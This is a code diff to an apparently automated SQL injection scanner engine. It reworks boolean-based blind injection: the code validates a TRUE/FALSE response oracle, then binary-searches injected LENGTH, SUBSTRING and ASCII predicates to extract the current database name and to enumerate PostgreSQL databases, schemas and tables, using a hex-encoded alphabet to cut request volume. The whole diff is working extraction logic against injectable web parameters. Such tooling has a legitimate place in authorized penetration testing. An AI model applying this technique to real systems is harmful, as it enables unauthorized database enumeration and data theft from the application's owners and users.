@@ -1975,7 +1975,7 @@ def _generic_boolean_scalar_extractor(
     report: Callable[..., None],
     baseline: ScannerObservation, true_suffix: str, false_suffix: str,
     *, request_budget: int = 1200,
-) -> tuple[Callable[[str], bool], Callable[[str, int, str, str], str]]:
+) -> tuple[Callable[[str], bool], Callable[..., str]]:
     """Create a dialect-agnostic Boolean oracle and bounded scalar reader."""
     from swarm.engines.sql.dbms import get_boolean_predicate_profiles
 
@@ -2000,6 +2000,7 @@ def _generic_boolean_scalar_extractor(
         raise ValueError("Persisted Boolean syntax cannot accept generic scalar predicates.")
     true_hash = _digest(baseline, selected, selected)
     control_hashes = []
+    control_observations: list[tuple[str, int, ScannerObservation, str]] = []
     used = 0
     for suffix in (true_suffix, true_suffix, false_suffix, false_suffix):
         candidate = selected + suffix
@@ -2008,88 +2009,143 @@ def _generic_boolean_scalar_extractor(
         if observed.status_code != baseline.status_code or _body_has_sql_error(
             observed.body.decode("utf-8", errors="replace")
         ):
-            raise ValueError("Boolean oracle did not pass fresh response verification.")
+            report(candidate, used, observed, "UNKNOWN_CLASS", phase="oracle_revalidation")
+            raise ValueError(
+                "Stored Boolean oracle revalidation failed: a control request was rejected "
+                "or returned a SQL error; metadata extraction was not started."
+            )
         control_digest = _digest(observed, selected, candidate)
         control_hashes.append(control_digest)
-        # The true class is anchored to the unmodified baseline. False controls
-        # remain UNKNOWN until the duplicated false control establishes its class.
-        report(
-            candidate, used, observed,
-            "TRUE_CLASS" if control_digest == true_hash else "UNKNOWN_CLASS",
+        control_observations.append((candidate, used, observed, control_digest))
+
+    true_controls_match = (
+        control_hashes[0] == true_hash and control_hashes[1] == true_hash
+    )
+    false_controls_repeat = control_hashes[2] == control_hashes[3]
+    false_is_distinct = control_hashes[2] != true_hash
+    if not (true_controls_match and false_controls_repeat and false_is_distinct):
+        # Do not promote an unclassified or unstable response to a FALSE oracle.
+        # Emit telemetry before aborting so the operator can see why revalidation
+        # failed. No scalar/catalog predicate is sent after this gate.
+        for candidate, repetition, observed, digest in control_observations:
+            oracle_class = "TRUE_CLASS" if digest == true_hash else "UNKNOWN_CLASS"
+            report(candidate, repetition, observed, oracle_class, phase="oracle_revalidation")
+        raise ValueError(
+            "Stored Boolean oracle revalidation failed: TRUE controls must match the "
+            "fresh baseline, and repeated FALSE controls must match each other while "
+            "remaining distinct from TRUE. Metadata extraction was not started."
         )
-    if (
-        control_hashes[0] != true_hash or control_hashes[1] != true_hash
-        or control_hashes[2] != control_hashes[3] or control_hashes[2] == true_hash
-    ):
-        raise ValueError("Boolean oracle response classes were not repeatable.")
+
     false_hash = control_hashes[2]
+    # Classify the false controls only after their repeated response establishes
+    # a stable class distinct from the fresh baseline.
+    for candidate, repetition, observed, digest in control_observations:
+        report(
+            candidate, repetition, observed,
+            "TRUE_CLASS" if digest == true_hash else "FALSE_CLASS",
+            phase="oracle_revalidation",
+        )
+
+    def predicate_once(predicate: str, phase: str) -> bool:
+        nonlocal used
+        if used >= request_budget:
+            raise ValueError("Boolean metadata request budget exhausted.")
+        candidate = selected + build_predicate_suffix(predicate) + "-- "
+        observed = request(_make_url(url, parameter, candidate))
+        used += 1
+        if observed.status_code != baseline.status_code or _body_has_sql_error(
+            observed.body.decode("utf-8", errors="replace")
+        ):
+            report(candidate, used, observed, "UNKNOWN_CLASS", phase=phase)
+            raise ValueError("Boolean scalar predicate was rejected by the DBMS.")
+        digest = _digest(observed, selected, candidate)
+        oracle_class = (
+            "TRUE_CLASS" if digest == true_hash
+            else "FALSE_CLASS" if digest == false_hash
+            else "UNKNOWN_CLASS"
+        )
+        report(candidate, used, observed, oracle_class, phase=phase)
+        if oracle_class == "UNKNOWN_CLASS":
+            raise ValueError("Boolean scalar predicate returned an unknown response class.")
+        return oracle_class == "TRUE_CLASS"
 
     def predicate_twice(predicate: str) -> bool:
-        nonlocal used
-        outcomes = []
-        for _ in range(2):
-            if used >= request_budget:
-                raise ValueError("Boolean metadata request budget exhausted.")
-            candidate = selected + build_predicate_suffix(predicate) + "-- "
-            observed = request(_make_url(url, parameter, candidate))
-            used += 1
-            if observed.status_code != baseline.status_code or _body_has_sql_error(
-                observed.body.decode("utf-8", errors="replace")
-            ):
-                report(candidate, used, observed, "UNKNOWN_CLASS")
-                raise ValueError("Boolean scalar predicate was rejected by the DBMS.")
-            digest = _digest(observed, selected, candidate)
-            oracle_class = (
-                "TRUE_CLASS" if digest == true_hash
-                else "FALSE_CLASS" if digest == false_hash
-                else "UNKNOWN_CLASS"
-            )
-            report(candidate, used, observed, oracle_class)
-            outcomes.append(True if oracle_class == "TRUE_CLASS" else False if oracle_class == "FALSE_CLASS" else None)
-        if outcomes[0] is None or outcomes[0] != outcomes[1]:
+        first = predicate_once(predicate, "result_verification")
+        second = predicate_once(predicate, "result_verification")
+        if first != second:
             raise ValueError("Boolean scalar predicate was not repeatable.")
-        return bool(outcomes[0])
+        return first
 
-    def extract(expression: str, max_length: int, length_function: str, substring_function: str) -> str:
+    def extract(
+        expression: str, max_length: int, length_function: str,
+        substring_function: str, *, character_alphabet: str | None = None,
+        verify_printable_range: bool = True, coalesce_expression: bool = True,
+    ) -> str:
         if length_function not in {"LENGTH", "LEN"} or substring_function not in {"SUBSTRING", "SUBSTR"}:
             raise ValueError("Unsupported Boolean metadata dialect functions.")
-        length_expr = f"{length_function}(COALESCE(({expression}),''))"
+        if not isinstance(verify_printable_range, bool) or not isinstance(coalesce_expression, bool):
+            raise ValueError("Boolean scalar verification options are invalid.")
+        if character_alphabet is not None:
+            if (not isinstance(character_alphabet, str) or not 2 <= len(character_alphabet) <= 64
+                    or len(set(character_alphabet)) != len(character_alphabet)
+                    or not character_alphabet.isascii()
+                    or any(ord(char) < 32 or ord(char) > 126 for char in character_alphabet)):
+                raise ValueError("Boolean scalar character alphabet is invalid.")
+            alphabet = "".join(sorted(character_alphabet))
+        else:
+            alphabet = None
+        length_value = f"COALESCE(({expression}),'')" if coalesce_expression else f"({expression})"
+        length_expr = f"{length_function}({length_value})"
         low, high = 0, max_length
         while low < high:
             middle = (low + high) // 2
-            if predicate_twice(f"{length_expr}>{middle}"):
+            if predicate_once(f"{length_expr}>{middle}", "scalar_extraction"):
                 low = middle + 1
             else:
                 high = middle
-        if low == max_length and predicate_twice(f"{length_expr}>{max_length}"):
+        if low == max_length and predicate_once(
+            f"{length_expr}>{max_length}", "scalar_extraction"
+        ):
             raise ValueError("Boolean metadata scalar exceeded its length bound.")
         output = []
         for position in range(1, low + 1):
             char_expr = f"ASCII({substring_function}(({expression}),{position},1))"
-            lo, hi = 32, 126
-            while lo < hi:
-                middle = (lo + hi) // 2
-                if predicate_twice(f"{char_expr}>{middle}"):
-                    lo = middle + 1
-                else:
-                    hi = middle
-            # One repeatable range predicate replaces two separate boundary
-            # checks without weakening the printable-ASCII validation. The
-            # original form repeats char_expr twice, which can push a dump cell
-            # expression over bounded request-input limits; use the equivalent
-            # single-reference NOT BETWEEN form when that would happen.
-            legacy_range = f"({char_expr}<32 OR {char_expr}>126)"
-            compact_range = f"({char_expr} NOT BETWEEN 32 AND 126)"
-            try:
-                legacy_candidate = (
-                    selected + build_predicate_suffix(legacy_range) + "-- "
-                )
-                use_legacy_range = len(legacy_candidate.encode("utf-8")) <= 512
-            except ValueError:
-                use_legacy_range = False
-            range_predicate = legacy_range if use_legacy_range else compact_range
-            if predicate_twice(range_predicate):
-                raise ValueError("Boolean metadata contained unsupported non-printable characters.")
+            if alphabet is None:
+                lo, hi = 32, 126
+                while lo < hi:
+                    middle = (lo + hi) // 2
+                    if predicate_once(f"{char_expr}>{middle}", "scalar_extraction"):
+                        lo = middle + 1
+                    else:
+                        hi = middle
+                if verify_printable_range:
+                    invalid_predicate = f"({char_expr}<32 OR {char_expr}>126)"
+                    compact_invalid = f"({char_expr} NOT BETWEEN 32 AND 126)"
+                    try:
+                        candidate = selected + build_predicate_suffix(invalid_predicate) + "-- "
+                        use_legacy = len(candidate.encode("utf-8")) <= 512
+                    except ValueError:
+                        use_legacy = False
+                    if predicate_once(
+                        invalid_predicate if use_legacy else compact_invalid,
+                        "scalar_extraction",
+                    ):
+                        raise ValueError("Boolean metadata contained unsupported non-printable characters.")
+            else:
+                # Catalog list expressions use a two-digit hexadecimal character
+                # length followed by a UTF-8 hex name. The alphabet contains
+                # only 16 symbols, requiring four binary-search predicates. The caller verifies the complete scalar
+                # against the database, so a separate membership request per
+                # character is redundant and only increases request volume.
+                lo, hi = 0, len(alphabet) - 1
+                while lo < hi:
+                    middle = (lo + hi) // 2
+                    if predicate_once(f"{char_expr}>{ord(alphabet[middle])}", "scalar_extraction"):
+                        lo = middle + 1
+                    else:
+                        hi = middle
+                output.append(alphabet[lo])
+                continue
             output.append(chr(lo))
         return "".join(output)
 
@@ -2111,12 +2167,12 @@ def enumerate_boolean_current_database(
 
     def report(
         value: str, repetition: int, observation: ScannerObservation,
-        oracle_class: str = "UNKNOWN_CLASS",
+        oracle_class: str = "UNKNOWN_CLASS", *, phase: str = "probe",
     ) -> None:
         if probe_callback is not None:
             outcome, failure_reason, _has_error = _probe_characteristics(observation, value)
             probe_callback({
-                "phase": "probe", "technique": "enumeration", "repetition": repetition,
+                "phase": phase, "technique": "enumeration", "repetition": repetition,
                 "status": observation.status_code, "duration_ms": observation.duration_ms,
                 "response_bytes": observation.response_bytes, "outcome": outcome,
                 "failure_reason": failure_reason[:240],
@@ -2156,6 +2212,9 @@ def enumerate_boolean_current_database(
                 expression, profile.max_database_name_bytes,
                 length_function, substring_function,
             )
+            escaped_database = database_name.replace("'", "''")
+            if not predicate(f"COALESCE(({expression}),'') = '{escaped_database}'"):
+                continue
             if (not database_name
                     or len(database_name.encode("utf-8")) > profile.max_database_name_bytes):
                 continue
@@ -2224,12 +2283,12 @@ def enumerate_postgresql_metadata(
         return request(candidate_url)
 
     def report(value: str, repetition: int, observation: ScannerObservation,
-               oracle_class: str = "UNKNOWN_CLASS") -> None:
+               oracle_class: str = "UNKNOWN_CLASS", *, phase: str = "probe") -> None:
         if probe_callback is None:
             return
         outcome, failure_reason, _has_error = _probe_characteristics(observation, value)
         probe_callback({
-            "phase": "probe", "technique": "enumeration",
+            "phase": phase, "technique": "enumeration",
             "repetition": repetition, "status": observation.status_code,
             "duration_ms": observation.duration_ms,
             "response_bytes": observation.response_bytes,
@@ -2247,10 +2306,26 @@ def enumerate_postgresql_metadata(
     )
 
     def extract_repeatable(expression: str) -> str:
-        first = scalar(expression, 200, "LENGTH", "SUBSTRING")
-        second = scalar(expression, 200, "LENGTH", "SUBSTRING")
-        if first != second:
-            raise ValueError("PostgreSQL catalog result was not repeatable.")
+        # Database/schema/table catalog lists use comma-delimited UTF-8 hex.
+        # The 17-symbol alphabet is retained because the delimiter is cheaper
+        # overall than adding a length prefix to every identifier. Full-scalar
+        # verification still protects against unstable or corrupted extraction.
+        # Column metadata includes type names, so it keeps the general
+        # printable-ASCII extractor. Both paths verify the complete recovered
+        # scalar below, making a per-character printable-range probe redundant.
+        character_alphabet = (
+            "0123456789abcdef," if operation in {"databases", "schemas", "tables"}
+            else None
+        )
+        first = scalar(
+            expression, 200, "LENGTH", "SUBSTRING",
+            character_alphabet=character_alphabet,
+            verify_printable_range=False,
+            coalesce_expression=(operation == "columns"),
+        )
+        escaped = first.replace("'", "''")
+        if not predicate(f"COALESCE(({expression}),'') = '{escaped}'"):
+            raise ValueError("PostgreSQL catalog result failed repeatable value verification.")
         return first
 
     current_database = ""
@@ -2267,7 +2342,7 @@ def enumerate_postgresql_metadata(
 
     if operation == "databases":
         raw = extract_repeatable(POSTGRESQL_ADAPTER.database_list_expression(10))
-        databases = POSTGRESQL_ADAPTER.decode_hex_list(raw, 10)
+        databases = tuple(sorted(POSTGRESQL_ADAPTER.decode_hex_list(raw, 10)))
         return SqlMetadataResult(
             database_name="", schemas=databases, tables=(), columns=(),
             extraction_mode="boolean-postgresql",
@@ -2276,7 +2351,7 @@ def enumerate_postgresql_metadata(
         )
     if operation == "schemas":
         raw = extract_repeatable(POSTGRESQL_ADAPTER.schema_list_expression(20))
-        schemas = POSTGRESQL_ADAPTER.decode_hex_list(raw, 20)
+        schemas = tuple(sorted(POSTGRESQL_ADAPTER.decode_hex_list(raw, 20)))
         return SqlMetadataResult(
             database_name=current_database, schemas=schemas, tables=(), columns=(),
             extraction_mode="boolean-postgresql",
@@ -2285,7 +2360,7 @@ def enumerate_postgresql_metadata(
         )
     if operation == "tables":
         raw = extract_repeatable(POSTGRESQL_ADAPTER.table_list_expression(schema_name, 25))
-        tables = POSTGRESQL_ADAPTER.decode_hex_list(raw, 25)
+        tables = tuple(sorted(POSTGRESQL_ADAPTER.decode_hex_list(raw, 25)))
         return SqlMetadataResult(
             database_name=current_database, schemas=(), tables=tables, columns=(),
             extraction_mode="boolean-postgresql",
